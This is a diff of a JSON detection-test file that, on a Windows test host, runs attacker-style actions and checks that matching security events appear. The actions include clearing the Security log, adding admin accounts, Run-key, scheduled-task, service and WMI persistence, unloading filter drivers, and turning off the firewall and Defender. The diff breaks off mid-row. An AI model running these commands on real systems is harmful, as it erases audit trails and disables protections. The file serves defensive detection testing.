@@ -1,1187 +1,812 @@
 {
   "format": 1,
   "setup": [
-    "sc.exe start AppIDSvc",
-    "auditpol.exe /backup \"/file:$work\\audit.csv\"",
-    "auditpol.exe /restore \"/file:$wef\\hyperi-windows-audit-policy.csv\"",
-    "& \"$wef\\Set-HyperiRunKeyAudit.ps1\"",
-    "& \"$wef\\Set-HyperiWefHost.ps1\" -SecurityLogSizeMB 192 -PowerShellLogSizeMB 64"
+    ["sc.exe", "start", "AppIDSvc"],
+    ["auditpol.exe", "/backup", "/file:C:\\{marker}-audit.csv"],
+    ["auditpol.exe", "/restore", "/file:wef\\hyperi-windows-audit-policy.csv"],
+    ["powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-File", "wef\\Set-HyperiRunKeyAudit.ps1"],
+    ["powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-File", "wef\\Set-HyperiWefHost.ps1", "-SecurityLogSizeMB", "192", "-PowerShellLogSizeMB", "64"]
   ],
   "cleanup": [
-    "& \"$wef\\Set-HyperiWefHost.ps1\" -Uninstall",
-    "& \"$wef\\Set-HyperiRunKeyAudit.ps1\" -Uninstall",
-    "auditpol.exe /restore \"/file:$work\\audit.csv\"",
-    "Remove-Item $work -Recurse -Force"
+    ["powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-File", "wef\\Set-HyperiWefHost.ps1", "-Uninstall"],
+    ["powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-File", "wef\\Set-HyperiRunKeyAudit.ps1", "-Uninstall"],
+    ["auditpol.exe", "/restore", "/file:C:\\{marker}-audit.csv"],
+    ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}-audit.csv\" -Recurse -Force"]
   ],
   "rows": [
     {
       "family": "win-security-event-log-service",
       "goal": "logs-cleared",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["wevtutil.exe", "cl", "Security"]
       ],
-      "as": "administrator, login",
-      "do": "wevtutil.exe cl Security",
-      "expect": {
-        "id": 1102,
-        "has": []
-      }
+      "expect": ["win-security-event-log-service"],
+      "shows": [">1102</EventID>"]
     },
     {
       "family": "win-event-log-service",
       "goal": "logs-cleared",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "New-EventLog -LogName {marker} -Source {marker}; Write-EventLog -LogName {marker} -Source {marker} -EventId 1 -Message a"],
+        ["wevtutil.exe", "cl", "{marker}"]
       ],
-      "as": "administrator, login",
-      "do": "New-EventLog -LogName $mark -Source $mark; Write-EventLog -LogName $mark -Source $mark -EventId 1 -Message a; wevtutil.exe cl $mark",
-      "undo": "Remove-EventLog -LogName $mark",
-      "expect": {
-        "id": 104,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-EventLog -LogName {marker}"]
+      ],
+      "expect": ["win-event-log-service"],
+      "shows": [">104</EventID>", "{marker}"]
     },
     {
       "family": "win-failed-logons",
       "goal": "sign-in-failed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["net.exe", "use", "\\\\127.0.0.1\\IPC$", "/user:{marker}", "not-a-password"]
       ],
-      "as": "administrator, login",
-      "do": "net.exe use \\\\127.0.0.1\\IPC$ /user:$mark not-a-password",
-      "expect": {
-        "id": 4625,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "expect": ["win-failed-logons"],
+      "shows": [">4625</EventID>", "{marker}"]
     },
     {
       "family": "win-accounts-changed",
       "goal": "account-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$password = \"Aa1-$(Get-Random -Maximum 99999999)\"; net.exe user {marker} $password /add"]
       ],
-      "as": "administrator, login",
-      "do": "net.exe user $mark $password /add",
-      "undo": "net.exe user $mark /delete",
-      "expect": {
-        "id": 4720,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["net.exe", "user", "{marker}", "/delete"]
+      ],
+      "expect": ["win-accounts-changed"],
+      "shows": [">4720</EventID>", "{marker}"]
     },
     {
       "family": "win-account-credentials-changed",
       "goal": "account-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$password = \"Aa1-$(Get-Random -Maximum 99999999)\"; net.exe user {marker} $password /add; net.exe user {marker} \"$password.1\""]
       ],
-      "as": "administrator, login",
-      "do": "net.exe user $mark $password /add; net.exe user $mark \"$password.1\"",
-      "undo": "net.exe user $mark /delete",
-      "expect": {
-        "id": 4724,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["net.exe", "user", "{marker}", "/delete"]
+      ],
+      "expect": ["win-account-credentials-changed"],
+      "shows": [">4724</EventID>", "{marker}"]
     },
     {
       "family": "win-local-group-member-added",
       "goal": "admin-group-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$password = \"Aa1-$(Get-Random -Maximum 99999999)\"; net.exe user {marker} $password /add; net.exe localgroup Administrators {marker} /add"]
       ],
-      "as": "administrator, login",
-      "do": "net.exe user $mark $password /add; net.exe localgroup Administrators $mark /add",
-      "undo": "net.exe user $mark /delete",
-      "expect": {
-        "id": 4732,
-        "has": [
-          "S-1-5-32-544"
-        ]
-      }
+      "undo": [
+        ["net.exe", "user", "{marker}", "/delete"]
+      ],
+      "expect": ["win-local-group-member-added"],
+      "shows": [">4732</EventID>", "S-1-5-32-544"]
     },
     {
       "family": "win-administrators-member-removed",
       "goal": "admin-group-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$password = \"Aa1-$(Get-Random -Maximum 99999999)\"; net.exe user {marker} $password /add; net.exe localgroup Administrators {marker} /add; net.exe localgroup Administrators {marker} /delete"]
       ],
-      "as": "administrator, login",
-      "do": "net.exe user $mark $password /add; net.exe localgroup Administrators $mark /add; net.exe localgroup Administrators $mark /delete",
-      "undo": "net.exe user $mark /delete",
-      "expect": {
-        "id": 4733,
-        "has": [
-          "S-1-5-32-544"
-        ]
-      }
+      "undo": [
+        ["net.exe", "user", "{marker}", "/delete"]
+      ],
+      "expect": ["win-administrators-member-removed"],
+      "shows": [">4733</EventID>", "S-1-5-32-544"]
     },
     {
       "family": "win-account-locked-out",
       "goal": "account-locked-out",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["net.exe", "accounts", "/lockoutthreshold:3"],
+        ["powershell.exe", "-NoProfile", "-Command", "$password = \"Aa1-$(Get-Random -Maximum 99999999)\"; net.exe user {marker} $password /add; $wrong = New-Object Management.Automation.PSCredential('{marker}', (ConvertTo-SecureString 'not-a-password' -AsPlainText -Force)); 1..4 | ForEach-Object { try { Start-Process \"$env:SystemRoot\\System32\\label.exe\" '/?' -Credential $wrong -WorkingDirectory $env:SystemRoot } catch { \"$_\" } }"]
       ],
-      "as": "administrator, login",
-      "do": "net.exe accounts /lockoutthreshold:3; net.exe user $mark $password /add; $wrong = New-Object Management.Automation.PSCredential($mark, (ConvertTo-SecureString 'not-a-password' -AsPlainText -Force)); 1..4 | ForEach-Object { try { Start-Process \"$env:SystemRoot\\System32\\label.exe\" '/?' -Credential $wrong -WorkingDirectory \"$env:SystemRoot\" } catch { \"$_\" } }; net.exe user $mark",
-      "undo": "net.exe accounts /lockoutthreshold:0; net.exe user $mark /delete",
-      "expect": {
-        "id": 4740,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["net.exe", "accounts", "/lockoutthreshold:0"],
+        ["net.exe", "user", "{marker}", "/delete"]
+      ],
+      "expect": ["win-account-locked-out"],
+      "shows": [">4740</EventID>", "{marker}"]
     },
     {
       "family": "win-domain-trusts-changed",
       "goal": "account-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["net.exe", "accounts", "/minpwlen:9"]
       ],
-      "as": "administrator, login",
-      "do": "net.exe accounts /minpwlen:9",
-      "undo": "net.exe accounts /minpwlen:0",
-      "expect": {
-        "id": 4739,
-        "has": []
-      }
+      "undo": [
+        ["net.exe", "accounts", "/minpwlen:0"]
+      ],
+      "expect": ["win-domain-trusts-changed"],
+      "shows": [">4739</EventID>"]
     },
     {
       "family": "win-scheduled-tasks",
       "goal": "startup-entry-added",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["schtasks.exe", "/create", "/tn", "{marker}", "/tr", "notepad.exe", "/sc", "once", "/st", "00:00", "/f"]
       ],
-      "as": "administrator, login",
-      "do": "schtasks.exe /create /tn $mark /tr notepad.exe /sc once /st 00:00 /f",
-      "undo": "schtasks.exe /delete /tn $mark /f",
-      "expect": {
-        "id": 106,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["schtasks.exe", "/delete", "/tn", "{marker}", "/f"]
+      ],
+      "expect": ["win-scheduled-tasks"],
+      "shows": [">106</EventID>", "{marker}"]
     },
     {
       "family": "win-tasks-created-deleted",
       "goal": "startup-entry-added",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["schtasks.exe", "/create", "/tn", "{marker}", "/tr", "notepad.exe", "/sc", "once", "/st", "00:00", "/f"]
       ],
-      "as": "administrator, login",
-      "do": "schtasks.exe /create /tn $mark /tr notepad.exe /sc once /st 00:00 /f",
-      "undo": "schtasks.exe /delete /tn $mark /f",
-      "expect": {
-        "id": 4698,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["schtasks.exe", "/delete", "/tn", "{marker}", "/f"]
+      ],
+      "expect": ["win-tasks-created-deleted"],
+      "shows": [">4698</EventID>", "{marker}"]
     },
     {
       "family": "win-tasks-created-deleted",
       "goal": "startup-entry-removed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["schtasks.exe", "/create", "/tn", "{marker}", "/tr", "notepad.exe", "/sc", "once", "/st", "00:00", "/f"],
+        ["schtasks.exe", "/delete", "/tn", "{marker}", "/f"]
       ],
-      "as": "administrator, login",
-      "do": "schtasks.exe /create /tn $mark /tr notepad.exe /sc once /st 00:00 /f; schtasks.exe /delete /tn $mark /f",
-      "expect": {
-        "id": 4699,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "expect": ["win-tasks-created-deleted"],
+      "shows": [">4699</EventID>", "{marker}"]
     },
     {
       "family": "win-task-updated",
       "goal": "startup-entry-added",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["schtasks.exe", "/create", "/tn", "{marker}", "/tr", "notepad.exe", "/sc", "once", "/st", "00:00", "/f"],
+        ["schtasks.exe", "/change", "/tn", "{marker}", "/tr", "write.exe", "/ru", "SYSTEM"]
       ],
-      "as": "administrator, login",
-      "do": "schtasks.exe /create /tn $mark /tr notepad.exe /sc once /st 00:00 /f; schtasks.exe /change /tn $mark /tr write.exe /ru SYSTEM",
-      "undo": "schtasks.exe /delete /tn $mark /f",
-      "expect": {
-        "id": 4702,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["schtasks.exe", "/delete", "/tn", "{marker}", "/f"]
+      ],
+      "expect": ["win-task-updated"],
+      "shows": [">4702</EventID>", "{marker}"]
     },
     {
       "family": "win-services-installed",
       "goal": "startup-entry-added",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["sc.exe", "create", "{marker}", "binPath=", "C:\\Windows\\System32\\label.exe"]
       ],
-      "as": "administrator, login",
-      "do": "sc.exe create $mark binPath= \"$env:SystemRoot\\System32\\label.exe\"",
-      "undo": "sc.exe delete $mark",
-      "expect": {
-        "id": 7045,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["sc.exe", "delete", "{marker}"]
+      ],
+      "expect": ["win-services-installed"],
+      "shows": [">7045</EventID>", "{marker}"]
     },
     {
       "family": "win-services-installed",
       "goal": "runner-registered",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["sc.exe", "create", "actions.runner.{marker}", "binPath=", "C:\\Windows\\System32\\label.exe"]
       ],
-      "as": "administrator, login",
-      "do": "sc.exe create actions.runner.$mark binPath= \"$env:SystemRoot\\System32\\label.exe\"",
-      "undo": "sc.exe delete actions.runner.$mark",
-      "expect": {
-        "id": 7045,
-        "has": [
-          "actions.runner.{mark}"
-        ]
-      }
+      "undo": [
+        ["sc.exe", "delete", "actions.runner.{marker}"]
+      ],
+      "expect": ["win-services-installed"],
+      "shows": [">7045</EventID>", "actions.runner.{marker}"]
     },
     {
       "family": "win-registry-changed",
       "goal": "startup-entry-added",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["reg.exe", "add", "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run", "/v", "{marker}", "/d", "notepad.exe", "/f"]
       ],
-      "as": "administrator, login",
-      "do": "reg.exe add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run /v $mark /d notepad.exe /f",
-      "undo": "reg.exe delete HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run /v $mark /f",
-      "expect": {
-        "id": 4657,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["reg.exe", "delete", "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run", "/v", "{marker}", "/f"]
+      ],
+      "expect": ["win-registry-changed"],
+      "shows": [">4657</EventID>", "{marker}"]
     },
     {
       "family": "win-system-time-changed",
       "goal": "clock-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "Set-Date (Get-Date).AddSeconds(1)"]
       ],
-      "as": "administrator, login",
-      "do": "Set-Date (Get-Date).AddSeconds(1)",
-      "expect": {
-        "id": 4616,
-        "has": [
-          "powershell"
-        ]
-      }
+      "expect": ["win-system-time-changed"],
+      "shows": [">4616</EventID>", "powershell"]
     },
     {
       "family": "win-audit-policy-changed",
       "goal": "audit-rules-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["auditpol.exe", "/set", "/subcategory:{0CCE9226-69AE-11D9-BED3-505054503030}", "/failure:enable"]
       ],
-      "as": "administrator, login",
-      "do": "auditpol.exe /set '/subcategory:{0CCE9226-69AE-11D9-BED3-505054503030}' /failure:enable",
-      "undo": "auditpol.exe /set '/subcategory:{0CCE9226-69AE-11D9-BED3-505054503030}' /failure:disable",
-      "expect": {
-        "id": 4719,
-        "has": [
-          "0CCE9226"
-        ]
-      }
+      "undo": [
+        ["auditpol.exe", "/set", "/subcategory:{0CCE9226-69AE-11D9-BED3-505054503030}", "/failure:disable"]
+      ],
+      "expect": ["win-audit-policy-changed"],
+      "shows": [">4719</EventID>", "0CCE9226"]
     },
     {
       "family": "win-audit-settings-changed",
       "goal": "audit-rules-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$password = \"Aa1-$(Get-Random -Maximum 99999999)\"; net.exe user {marker} $password /add"],
+        ["auditpol.exe", "/set", "/user:{marker}", "/subcategory:{0CCE9226-69AE-11D9-BED3-505054503030}", "/success:enable", "/include"]
       ],
-      "as": "administrator, login",
-      "do": "net.exe user $mark $password /add; auditpol.exe /set /user:$mark '/subcategory:{0CCE9226-69AE-11D9-BED3-505054503030}' /success:enable /include",
-      "undo": "auditpol.exe /remove /user:$mark; net.exe user $mark /delete",
-      "expect": {
-        "id": 4912,
-        "has": []
-      }
+      "undo": [
+        ["auditpol.exe", "/remove", "/user:{marker}"],
+        ["net.exe", "user", "{marker}", "/delete"]
+      ],
+      "expect": ["win-audit-settings-changed"],
+      "shows": [">4912</EventID>"]
     },
     {
       "family": "win-user-rights-changed",
       "goal": "account-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:SystemDrive\\{marker}\"; Set-Content \"$env:SystemDrive\\{marker}\\rights.inf\" '[Unicode]', 'Unicode=yes', '[Version]', 'signature=\"$CHICAGO$\"', 'Revision=1', '[Privilege Rights]', 'SeCreateTokenPrivilege = *S-1-5-32-546'"],
+        ["secedit.exe", "/configure", "/db", "C:\\{marker}\\given.sdb", "/cfg", "C:\\{marker}\\rights.inf", "/areas", "USER_RIGHTS"]
       ],
-      "as": "administrator, login",
-      "do": "Set-Content \"$work\\$mark.inf\" '[Unicode]', 'Unicode=yes', '[Version]', 'signature=\"$CHICAGO$\"', 'Revision=1', '[Privilege Rights]', 'SeCreateTokenPrivilege = *S-1-5-32-546'; secedit.exe /configure /db \"$work\\$mark.sdb\" /cfg \"$work\\$mark.inf\" /areas USER_RIGHTS",
-      "undo": "(Get-Content \"$work\\$mark.inf\") -replace '\\*S-1-5-32-546' | Set-Content \"$work\\$mark.inf\"; secedit.exe /configure /db \"$work\\$mark-2.sdb\" /cfg \"$work\\$mark.inf\" /areas USER_RIGHTS",
-      "expect": {
-        "id": 4704,
-        "has": [
-          "SeCreateTokenPrivilege"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "(Get-Content \"$env:SystemDrive\\{marker}\\rights.inf\") -replace '\\*S-1-5-32-546' | Set-Content \"$env:SystemDrive\\{marker}\\rights.inf\""],
+        ["secedit.exe", "/configure", "/db", "C:\\{marker}\\taken.sdb", "/cfg", "C:\\{marker}\\rights.inf", "/areas", "USER_RIGHTS"],
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}\" -Recurse -Force"]
+      ],
+      "expect": ["win-user-rights-changed"],
+      "shows": [">4704</EventID>", "SeCreateTokenPrivilege"]
     },
     {
       "family": "win-wef-flow-test",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "New-EventLog -LogName Application -Source HyperI-WEF-Test; Write-EventLog -LogName Application -Source HyperI-WEF-Test -EventId 1 -Message {marker}"]
       ],
-      "as": "administrator, login",
-      "do": "New-EventLog -LogName Application -Source HyperI-WEF-Test; Write-EventLog -LogName Application -Source HyperI-WEF-Test -EventId 1 -Message $mark",
-      "undo": "Remove-EventLog -Source HyperI-WEF-Test",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-EventLog -Source HyperI-WEF-Test"]
+      ],
+      "expect": ["win-wef-flow-test"],
+      "shows": [">1</EventID>", "{marker}"]
     },
     {
       "family": "win-firewall-settings-changed",
       "goal": "firewall-turned-off",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "Set-NetFirewallProfile -Profile Private -Enabled False"]
       ],
-      "as": "administrator, login",
-      "do": "Set-NetFirewallProfile -Profile Private -Enabled False",
-      "undo": "Set-NetFirewallProfile -Profile Private -Enabled True",
-      "expect": {
-        "id": [
-          2002,
-          2003,
-          2082
-        ],
-        "has": []
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Set-NetFirewallProfile -Profile Private -Enabled True"]
+      ],
+      "expect": ["win-firewall-settings-changed"]
     },
     {
       "family": "win-powershell-warning",
       "goal": "suspicious-script-block",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "'{marker} AdjustTokenPrivileges'"]
       ],
-      "as": "administrator, login",
-      "do": "powershell.exe -NoProfile -Command \"'$mark AdjustTokenPrivileges'\"",
-      "expect": {
-        "id": 4104,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "expect": ["win-powershell-warning"],
+      "shows": [">4104</EventID>", "{marker}"]
     },
     {
       "family": "win-wmi-consumer",
       "goal": "wmi-consumer-added",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$query = @{ Name = '{marker}'; EventNamespace = 'root\\cimv2'; QueryLanguage = 'WQL'; Query = \"SELECT * FROM __InstanceCreationEvent WITHIN 9999 WHERE TargetInstance ISA 'Win32_NTDomain'\" }; $filter = Set-WmiInstance -Namespace root\\subscription -Class __EventFilter -Arguments $query; $consumer = Set-WmiInstance -Namespace root\\subscription -Class CommandLineEventConsumer -Arguments @{ Name = '{marker}'; CommandLineTemplate = 'label.exe /?' }; $null = Set-WmiInstance -Namespace root\\subscription -Class __FilterToConsumerBinding -Arguments @{ Filter = $filter; Consumer = $consumer }"]
       ],
-      "as": "administrator, login",
-      "do": "$query = @{ Name = $mark; EventNamespace = 'root\\cimv2'; QueryLanguage = 'WQL'; Query = \"SELECT * FROM __InstanceCreationEvent WITHIN 9999 WHERE TargetInstance ISA 'Win32_NTDomain'\" }; $filter = Set-WmiInstance -Namespace root\\subscription -Class __EventFilter -Arguments $query; $consumer = Set-WmiInstance -Namespace root\\subscription -Class CommandLineEventConsumer -Arguments @{ Name = $mark; CommandLineTemplate = 'label.exe /?' }; $null = Set-WmiInstance -Namespace root\\subscription -Class __FilterToConsumerBinding -Arguments @{ Filter = $filter; Consumer = $consumer }",
-      "undo": "foreach ($class in '__FilterToConsumerBinding', 'CommandLineEventConsumer', '__EventFilter') { Get-WmiObject -Namespace root\\subscription -Class $class | Where-Object { $_.__RELPATH -like \"*$mark*\" } | Remove-WmiObject }",
-      "expect": {
-        "id": 5861,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "foreach ($class in '__FilterToConsumerBinding', 'CommandLineEventConsumer', '__EventFilter') { Get-WmiObject -Namespace root\\subscription -Class $class | Where-Object { $_.__RELPATH -like '*{marker}*' } | Remove-WmiObject }"]
+      ],
+      "expect": ["win-wmi-consumer"],
+      "shows": [">5861</EventID>", "{marker}"]
     },
     {
       "family": "include_wmi_create",
       "goal": "wmi-consumer-added",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$query = @{ Name = '{marker}'; EventNamespace = 'root\\cimv2'; QueryLanguage = 'WQL'; Query = \"SELECT * FROM __InstanceCreationEvent WITHIN 9999 WHERE TargetInstance ISA 'Win32_NTDomain'\" }; $filter = Set-WmiInstance -Namespace root\\subscription -Class __EventFilter -Arguments $query; $consumer = Set-WmiInstance -Namespace root\\subscription -Class CommandLineEventConsumer -Arguments @{ Name = '{marker}'; CommandLineTemplate = 'label.exe /?' }; $null = Set-WmiInstance -Namespace root\\subscription -Class __FilterToConsumerBinding -Arguments @{ Filter = $filter; Consumer = $consumer }"]
       ],
-      "as": "administrator, login",
-      "do": "$query = @{ Name = $mark; EventNamespace = 'root\\cimv2'; QueryLanguage = 'WQL'; Query = \"SELECT * FROM __InstanceCreationEvent WITHIN 9999 WHERE TargetInstance ISA 'Win32_NTDomain'\" }; $filter = Set-WmiInstance -Namespace root\\subscription -Class __EventFilter -Arguments $query; $consumer = Set-WmiInstance -Namespace root\\subscription -Class CommandLineEventConsumer -Arguments @{ Name = $mark; CommandLineTemplate = 'label.exe /?' }; $null = Set-WmiInstance -Namespace root\\subscription -Class __FilterToConsumerBinding -Arguments @{ Filter = $filter; Consumer = $consumer }",
-      "undo": "foreach ($class in '__FilterToConsumerBinding', 'CommandLineEventConsumer', '__EventFilter') { Get-WmiObject -Namespace root\\subscription -Class $class | Where-Object { $_.__RELPATH -like \"*$mark*\" } | Remove-WmiObject }",
-      "expect": {
-        "id": 20,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "foreach ($class in '__FilterToConsumerBinding', 'CommandLineEventConsumer', '__EventFilter') { Get-WmiObject -Namespace root\\subscription -Class $class | Where-Object { $_.__RELPATH -like '*{marker}*' } | Remove-WmiObject }"]
+      ],
+      "expect": ["include_wmi_create"],
+      "shows": [">20</EventID>", "{marker}"]
     },
     {
       "family": "win-filter-driver-unloaded",
       "goal": "kernel-module-loaded",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$loaded = fltmc.exe filters; $driver = 'storqosflt', 'bindflt', 'wcifs', 'luafv' | Where-Object { $loaded -match \"^$_\\s\" } | Select-Object -First 1; Set-Content \"$env:SystemDrive\\{marker}.txt\" $driver; fltmc.exe unload $driver"]
       ],
-      "as": "administrator, login",
-      "do": "fltmc.exe unload $filterDriver",
-      "undo": "fltmc.exe load $filterDriver",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{filterDriver}"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "fltmc.exe load (Get-Content \"$env:SystemDrive\\{marker}.txt\"); Remove-Item \"$env:SystemDrive\\{marker}.txt\""]
+      ],
+      "expect": ["win-filter-driver-unloaded"],
+      "shows": [">1</EventID>"]
     },
     {
       "family": "win-applocker-blocked",
       "goal": "program-blocked",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:SystemDrive\\{marker}\"; Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$env:SystemDrive\\{marker}\\label.exe\"; Set-Content \"$env:SystemDrive\\{marker}\\policy.xml\" \"<AppLockerPolicy Version='1'><RuleCollection Type='Exe' EnforcementMode='Enabled'><FilePathRule Id='921cc481-6e17-4653-8f75-050b80acca20' Name='all' Description='' UserOrGroupSid='S-1-1-0' Action='Allow'><Conditions><FilePathCondition Path='*'/></Conditions></FilePathRule><FilePathRule Id='921cc481-6e17-4653-8f75-050b80acca21' Name='one' Description='' UserOrGroupSid='S-1-1-0' Action='Deny'><Conditions><FilePathCondition Path='$env:SystemDrive\\{marker}\\*'/></Conditions></FilePathRule></RuleCollection></AppLockerPolicy>\"; Set-AppLockerPolicy -XmlPolicy \"$env:SystemDrive\\{marker}\\policy.xml\"; $last = (Get-Date).AddMinutes(2); do { Start-Sleep -Seconds 3; $blocked = $false; try { $null = & \"$env:SystemDrive\\{marker}\\label.exe\" /? } catch { $blocked = $true } } until ($blocked -or (Get-Date) -gt $last); \"Blocked: $blocked\""]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force \"$work\\$mark\"; Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$work\\$mark\\label.exe\"; Set-Content \"$work\\$mark.xml\" \"<AppLockerPolicy Version='1'><RuleCollection Type='Exe' EnforcementMode='Enabled'><FilePathRule Id='921cc481-6e17-4653-8f75-050b80acca20' Name='all' Description='' UserOrGroupSid='S-1-1-0' Action='Allow'><Conditions><FilePathCondition Path='*'/></Conditions></FilePathRule><FilePathRule Id='921cc481-6e17-4653-8f75-050b80acca21' Name='one' Description='' UserOrGroupSid='S-1-1-0' Action='Deny'><Conditions><FilePathCondition Path='$work\\$mark\\*'/></Conditions></FilePathRule></RuleCollection></AppLockerPolicy>\"; Set-AppLockerPolicy -XmlPolicy \"$work\\$mark.xml\"; $last = (Get-Date).AddMinutes(2); do { Start-Sleep -Seconds 3; $blocked = $false; try { $null = & \"$work\\$mark\\label.exe\" /? } catch { $blocked = $true } } until ($blocked -or (Get-Date) -gt $last); \"Blocked: $blocked\"",
-      "undo": "Set-Content \"$work\\$mark.xml\" \"<AppLockerPolicy Version='1'/>\"; Set-AppLockerPolicy -XmlPolicy \"$work\\$mark.xml\"",
-      "expect": {
-        "id": 8004,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Set-Content \"$env:SystemDrive\\{marker}\\policy.xml\" \"<AppLockerPolicy Version='1'/>\"; Set-AppLockerPolicy -XmlPolicy \"$env:SystemDrive\\{marker}\\policy.xml\""],
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}\" -Recurse -Force"]
+      ],
+      "expect": ["win-applocker-blocked"],
+      "shows": [">8004</EventID>", "{marker}"]
     },
     {
       "family": "win-defender-turned-off",
       "goal": "protection-turned-off",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "needs": {"roles": ["defender"]},
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "Set-MpPreference -DisableRealtimeMonitoring $false; Start-Sleep -Seconds 5; Set-MpPreference -DisableRealtimeMonitoring $true"]
       ],
-      "as": "administrator, login",
-      "needs": "defender",
